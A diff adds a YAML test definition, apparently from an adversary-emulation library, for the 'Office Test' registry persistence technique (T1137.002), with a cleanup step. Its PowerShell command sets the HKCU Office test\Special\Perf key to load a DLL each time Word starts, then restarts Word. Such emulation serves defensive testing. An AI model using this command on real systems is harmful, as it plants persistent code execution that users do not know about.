@@ -1,0 +1,21 @@
+technique_id: T1137.002
+name: 'Office Application Startup: Office Test'
+platform: windows
+tests:
+- name: Office Application Startup Test Persistence (HKCU)
+  description: 'Office Test Registry location exists that allows a user to specify
+    an arbitrary DLL that will be executed every time an Office
+
+    application is started. Key is used for debugging purposes. Not created by default
+    & exist in HKCU & HKLM hives.'
+  command: "$wdApp = New-Object -COMObject \"Word.Application\"\nif(-not $wdApp.path.contains(\"\
+    Program Files (x86)\"))  \n{\n  Write-Host \"64-bit Office\"\n  reg add \"HKEY_CURRENT_USER\\\
+    Software\\Microsoft\\Office test\\Special\\Perf\" /t REG_SZ /d \"PathToAtomicsFolder\\\
+    T1137.002\\bin\\officetest_x64.dll\" /f       \n}\nelse{\n  Write-Host \"32-bit\
+    \ Office\"\n  reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Office test\\\
+    Special\\Perf\" /t REG_SZ /d \"PathToAtomicsFolder\\T1137.002\\bin\\officetest_x86.dll\"\
+    \ /f\n}\nStop-Process -Name \"WinWord\" \nStart-Process \"WinWord\"\n"
+  cleanup: 'Stop-Process -Name "notepad","WinWord" -ErrorAction Ignore
+
+    Remove-Item "HKCU:\Software\Microsoft\Office test\Special\Perf" -ErrorAction Ignore'
+  input_arguments: {}
